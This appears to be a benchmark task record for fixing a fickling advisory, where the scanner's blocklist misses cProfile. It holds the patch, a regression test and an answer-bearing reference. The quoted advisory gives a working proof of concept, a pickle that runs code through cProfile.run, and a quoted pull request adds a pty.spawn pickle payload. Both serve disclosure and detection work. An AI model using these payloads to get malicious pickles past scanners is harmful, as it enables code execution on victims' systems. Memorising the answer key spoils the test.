@@ -1,0 +1,210 @@
+{
+  "id": "GHSA-p523-jq9w-64x9",
+  "aliases": [
+    "CVE-2026-22607",
+    "PYSEC-2026-1371"
+  ],
+  "cwes": [
+    "CWE-184",
+    "CWE-502"
+  ],
+  "severity": "HIGH",
+  "package": "fickling",
+  "repo": {
+    "owner": "trailofbits",
+    "name": "fickling",
+    "url": "https://github.com/trailofbits/fickling"
+  },
+  "base_commit": "9a2b3f89bd0598b528d62c10a64c1986fcb09f66",
+  "fix_commit": "dc8ae12966edee27a78fe05c5745171a2b138d43",
+  "python_requires": ">=3.9",
+  "changed_source_files": [
+    "fickling/fickle.py"
+  ],
+  "changed_test_files": [
+    "test/test_bypasses.py"
+  ],
+  "source_patch": "diff --git a/fickling/fickle.py b/fickling/fickle.py\nindex 7f2ea65..9745d4b 100644\n--- a/fickling/fickle.py\n+++ b/fickling/fickle.py\n@@ -879,6 +879,7 @@ on the Pickled object instead\"\"\"\n                 \"marshal\",\n                 \"types\",\n                 \"runpy\",\n+                \"cProfile\",\n             ):\n                 yield node\n             elif \"eval\" in (n.name for n in node.names):\n",
+  "test_patch": "diff --git a/test/test_bypasses.py b/test/test_bypasses.py\nindex 1dd1067..ce980f7 100644\n--- a/test/test_bypasses.py\n+++ b/test/test_bypasses.py\n@@ -111,3 +111,31 @@ class TestBypasses(TestCase):\n             res.detailed_results()[\"AnalysisResult\"].get(\"UnsafeImports\"),\n             \"from runpy import run_path\",\n         )\n+\n+    # https://github.com/trailofbits/fickling/security/advisories/GHSA-p523-jq9w-64x9\n+    def test_missing_cprofile(self):\n+        pickled = Pickled(\n+            [\n+                op.Proto.create(5),\n+                op.Frame(58),\n+                op.ShortBinUnicode(\"cProfile\"),\n+                op.Memoize(),\n+                op.ShortBinUnicode(\"run\"),\n+                op.Memoize(),\n+                op.StackGlobal(),\n+                op.Memoize(),\n+                op.ShortBinUnicode(\"print('CPROFILE_RCE_CONFIRMED')\"),\n+                op.Memoize(),\n+                op.TupleOne(),\n+                op.Memoize(),\n+                op.Reduce(),\n+                op.Memoize(),\n+                op.Stop(),\n+            ]\n+        )\n+        res = check_safety(pickled)\n+        self.assertGreater(res.severity, Severity.LIKELY_SAFE)\n+        self.assertEqual(\n+            res.detailed_results()[\"AnalysisResult\"].get(\"UnsafeImports\"),\n+            \"from cProfile import run\",\n+        )\n",
+  "summary": "Fickling Blocklist Bypass: cProfile.run()",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `fickling` has a security vulnerability (CWE-184, CWE-502). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "test.test_bypasses.TestBypasses::test_missing_cprofile"
+  ],
+  "p2p_tests": [
+    "test.test_bypasses.TestBypasses::test_missing_marshal_and_types",
+    "test.test_bypasses.TestBypasses::test_missing_pty_unsafe_imports_ghsa",
+    "test.test_bypasses.TestBypasses::test_missing_pty_unsafe_imports_pr",
+    "test.test_bypasses.TestBypasses::test_missing_runpy"
+  ],
+  "test_files": [
+    "test/test_bypasses.py"
+  ],
+  "python": "3.9",
+  "n_before_pass": 4,
+  "n_after_pass": 5,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "backports.asyncio.runner==1.2.0",
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "exceptiongroup==1.3.1",
+    "freezegun==1.5.5",
+    "idna==3.20",
+    "iniconfig==2.1.0",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pip==23.0.1",
+    "pluggy==1.6.0",
+    "Pygments==2.21.0",
+    "pytest==8.4.2",
+    "pytest-asyncio==1.2.0",
+    "pytest-mock==3.15.1",
+    "python-dateutil==3.0.0",
+    "PyYAML==6.0.3",
+    "requests==2.32.5",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "stdlib-list==0.11.1",
+    "tomli==2.5.0",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.6.3",
+    "wheel==0.45.1"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-p523-jq9w-64x9",
+      "summary": "Fickling Blocklist Bypass: cProfile.run()",
+      "details": "# Fickling's assessment\n\n`cProfile` was added to the list of unsafe imports (https://github.com/trailofbits/fickling/commit/dc8ae12966edee27a78fe05c5745171a2b138d43).\n\n# Original report\n\n## Description\n\n### Summary\n\nFickling versions up to and including 0.1.6 do not treat Python's `cProfile` module as unsafe. Because of this, a malicious pickle that uses `cProfile.run()` is classified as SUSPICIOUS instead of OVERTLY_MALICIOUS.\n\nIf a user relies on Fickling's output to decide whether a pickle is safe to deserialize, this misclassification can lead them to execute attacker-controlled code on their system.\n\nThis affects any workflow or product that uses Fickling as a security gate for pickle deserialization.\n\n### Details\n\nThe `cProfile` module is missing from fickling's block list of unsafe module imports in `fickling/analysis.py`. This is the same root cause as CVE-2025-67748 (pty) and CVE-2025-67747 (marshal/types).\n\nIncriminated source code:\n\n- File: `fickling/analysis.py`\n- Class: `UnsafeImports`\n- Issue: The blocklist does not include `cProfile`, `cProfile.run`, or `cProfile.runctx`\n\nReference to similar fix:\n\n- PR #187 added `pty` to the blocklist to fix CVE-2025-67748\n- PR #108 documented the blocklist approach\n- The same fix pattern should be applied for `cProfile`\n\nHow the bypass works:\n\n1. Attacker creates a pickle using `cProfile.run()` in `__reduce__`\n2. `cProfile.run()` accepts a Python code string and executes it directly (C-accelerated version of profile.run)\n3. Fickling's `UnsafeImports` analysis does not flag `cProfile` as dangerous\n4. Only the `UnusedVariables` heuristic triggers, resulting in SUSPICIOUS severity\n5. The pickle should be rated OVERTLY_MALICIOUS like `os.system`, `eval`, and `exec`\n\nTested behavior (fickling 0.1.6):\n\n| Function | Fickling Severity | RCE Capable |\n|----------|-------------------|-------------|\n| os.system | LIKELY_OVERTLY_MALICIOUS | Yes |\n| eval | OVERTLY_MALICIOUS | Yes |\n| exec | OVERTLY_MALICIOUS | Yes |\n| cProfile.run | SUSPICIOUS | Yes ← BYPASS |\n| cProfile.runctx | SUSPICIOUS | Yes ← BYPASS |\n\nSuggested fix:\n\nAdd to the unsafe imports blocklist in `fickling/analysis.py`:\n- `cProfile`\n- `cProfile.run`\n- `cProfile.runctx`\n- `_lsprof` (underlying C module)\n\n## PoC\n\nComplete instructions, including specific configuration details, to reproduce the vulnerability.\n\nEnvironment:\n- Python 3.13.2\n- fickling 0.1.6 (latest version, installed via pip)\n\n### Step 1: Create malicious pickle\n\n```python\nimport pickle\nimport cProfile\n\nclass MaliciousPayload:\n    def __reduce__(self):\n        return (cProfile.run, (\"print('CPROFILE_RCE_CONFIRMED')\",))\n\nwith open(\"malicious.pkl\", \"wb\") as f:\n    pickle.dump(MaliciousPayload(), f)\n```\n\n### Step 2: Analyze with fickling\n\n```python\nfrom fickling.fickle import Pickled\nfrom fickling.analysis import check_safety\n\nwith open('malicious.pkl', 'rb') as f:\n    data = f.read()\n\npickled = Pickled.load(data)\nresult = check_safety(pickled)\nprint(f\"Severity: {result.severity}\")\nprint(f\"Analysis: {result}\")\n```\n\nExpected output (if properly detected):\n```\nSeverity: Severity.OVERTLY_MALICIOUS\n```\n\nActual output (bypass confirmed):\n```\nSeverity: Severity.SUSPICIOUS\nAnalysis: Variable `_var0` is assigned value `run(...)` but unused afterward; this is suspicious and indicative of a malicious pickle file\n```\n\n### Step 3: Prove RCE by loading the pickle\n\n```bash\npython -c \"import pickle; pickle.load(open('malicious.pkl', 'rb'))\"\n```\n\nOutput\n```\nCPROFILE_RCE_CONFIRMED\n         4 function calls in 0.000 seconds\n\n   Ordered by: standard name\n\n   ncalls  tottime  percall  cumtime  percall filename:lineno(function)\n        1    0.000    0.000    0.000    0.000 <string>:1(<module>)\n        1    0.000    0.000    0.000    0.000 {built-in method builtins.exec}\n        1    0.000    0.000    0.000    0.000 {built-in method builtins.print}\n        1    0.000    0.000    0.000    0.000 {method 'disable' of '_lsprof.Profiler' objects}\n```\n\nCheck: The code executes, proving RCE.\n\n### Pickle disassembly (evidence):\n\n```\n    0: \\x80 PROTO      5\n    2: \\x95 FRAME      58\n   11: \\x8c SHORT_BINUNICODE 'cProfile'\n   21: \\x94 MEMOIZE    (as 0)\n   22: \\x8c SHORT_BINUNICODE 'run'\n   27: \\x94 MEMOIZE    (as 1)\n   28: \\x93 STACK_GLOBAL\n   29: \\x94 MEMOIZE    (as 2)\n   30: \\x8c SHORT_BINUNICODE \"print('CPROFILE_RCE_CONFIRMED')\"\n   63: \\x94 MEMOIZE    (as 3)\n   64: \\x85 TUPLE1\n   65: \\x94 MEMOIZE    (as 4)\n   66: R    REDUCE\n   67: \\x94 MEMOIZE    (as 5)\n   68: .    STOP\nhighest protocol among opcodes = 4\n```\n\n## Impact\n\nVulnerability Type:\n\nIncomplete blocklist leading to safety check bypass (CWE-184) and arbitrary code execution via insecure deserialization (CWE-502).\n\nWho is impacted:\n\nAny user or system that relies on fickling to vet pickle files for security issues before loading them. This includes:\n- ML model validation pipelines\n- Model hosting platforms (Hugging Face, MLflow, etc.)\n- Security scanning tools that use fickling\n- CI/CD pipelines that validate pickle artifacts\n\nAttack scenario:\n\nAn attacker uploads a malicious ML model or pickle file to a model repository. The victim's pipeline uses fickling to scan uploads. Fickling rates the file as \"SUSPICIOUS\" (not \"OVERTLY_MALICIOUS\"), so the file is not rejected. When the victim loads the model, arbitrary code executes on their system.\n\nWhy cProfile.run() is dangerous:\n\nUnlike `runpy.run_path()` which requires a file on disk, `cProfile.run()` takes a code string directly. This means the entire attack is self-contained in the pickle - no external files needed. Python docs explicitly state that `cProfile.run()` takes \"a single argument that can be passed to the exec() function\".\n\n`cProfile` is the C-accelerated version and is more commonly available than `profile`. It's also the recommended profiler per Python docs (\"cProfile is recommended for most users\"), so it's present in virtually all Python installations.\n\nSeverity: HIGH\n\n- The attacker achieves arbitrary code execution\n- The security control (fickling) is specifically designed to prevent this\n- The bypass requires no special conditions beyond crafting the pickle with cProfile\n- Attack is fully self-contained (no external files needed)\n- cProfile is more commonly used than profile, increasing attack surface",
+      "aliases": [
+        "CVE-2026-22607",
+        "PYSEC-2026-1371"
+      ],
+      "published": "2026-01-09T21:04:22Z",
+      "modified": "2026-07-07T17:57:35.815098015Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-184",
+        "CWE-502"
+      ],
+      "affected": [
+        {
+          "package": "fickling",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "0.1.7"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/security/advisories/GHSA-565g-hwwr-4pp3"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/security/advisories/GHSA-p523-jq9w-64x9"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/security/advisories/GHSA-r7v6-mfhq-g3m2"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-22607"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/pull/108"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/pull/187"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/pull/195"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/commit/dc8ae12966edee27a78fe05c5745171a2b138d43"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/trailofbits/fickling"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/blob/977b0769c13537cd96549c12bb537f05464cf09c/test/test_bypasses.py#L116"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/releases/tag/v0.1.7"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-p523-jq9w-64x9",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "dc8ae12966edee27a78fe05c5745171a2b138d43",
+      "authored_at": "2026-01-07T23:13:03+01:00",
+      "committed_at": "2026-01-09T18:42:19+01:00",
+      "message": "Add cProfile to unsafe imports\n\nSee GHSA-p523-jq9w-64x9.",
+      "url": "https://github.com/trailofbits/fickling/commit/dc8ae12966edee27a78fe05c5745171a2b138d43"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 108,
+        "url": "https://github.com/trailofbits/fickling/pull/108",
+        "title": "Add pty to unsafeimports",
+        "body": "The following code produces a pickle file that fickling fails to detect as malicious:\r\n\r\n```\r\nimport pickle\r\nimport pickletools\r\n\r\npayload = b'''(cpty\\nspawn\\nS\"id\"\\no.'''\r\npickletools.dis(payload, annotate=1)\r\n\r\nwith open('pwn.pkl', 'wb') as f:\r\n    f.write(payload)\r\n```\r\n\r\nThis is because this technique uses `pty` and does not leave _var0 unused. This PR adds `pty` to `unsafe_imports` as a quick fix to ensure the primitive behind this technique is detected.",
+        "merged_at": null,
+        "merge_commit_sha": null
+      },
+      {
+        "status": "ok",
+        "number": 187,
+        "url": "https://github.com/trailofbits/fickling/pull/187",
+        "title": "Add pty to unsafe modules",
+        "body": "See https://github.com/trailofbits/fickling/security/advisories/GHSA-r7v6-mfhq-g3m2.",
+        "merged_at": "2025-12-15T16:00:42Z",
+        "merge_commit_sha": "2a763ab3c742c89ab33dfe0314277919a520c2ef"
+      },
+      {
+        "status": "ok",
+        "number": 195,
+        "url": "https://github.com/trailofbits/fickling/pull/195",
+        "title": "Address recent security reports",
+        "body": "This fixes [GHSA-wfq2-52f7-7qvj](https://github.com/trailofbits/fickling/security/advisories/GHSA-wfq2-52f7-7qvj), [GHSA-q5qq-mvfm-j35x](https://github.com/trailofbits/fickling/security/advisories/GHSA-q5qq-mvfm-j35x), [GHSA-p523-jq9w-64x9](https://github.com/trailofbits/fickling/security/advisories/GHSA-p523-jq9w-64x9), [GHSA-5hvc-6wx8-mvv4](https://github.com/trailofbits/fickling/security/advisories/GHSA-5hvc-6wx8-mvv4), [GHSA-h4rm-mm56-xf63](https://github.com/trailofbits/fickling/security/advisories/GHSA-h4rm-mm56-xf63). \r\n\r\nThe changes are mostly additions to the list of unsafe imports, with the exception of [GHSA-h4rm-mm56-xf63](https://github.com/trailofbits/fickling/security/advisories/GHSA-h4rm-mm56-xf63) that required emitting AST nodes for builtins imports, and [GHSA-q5qq-mvfm-j35x](https://github.com/trailofbits/fickling/security/advisories/GHSA-q5qq-mvfm-j35x) for which we now extract top-level package names instead of comparing the full import name to the blocklist of unsafe imports.",
+        "merged_at": "2026-01-09T17:42:20Z",
+        "merge_commit_sha": "0a908edb764b2febcc1ff52545a5d56e53a1a215"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T14:39:40+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
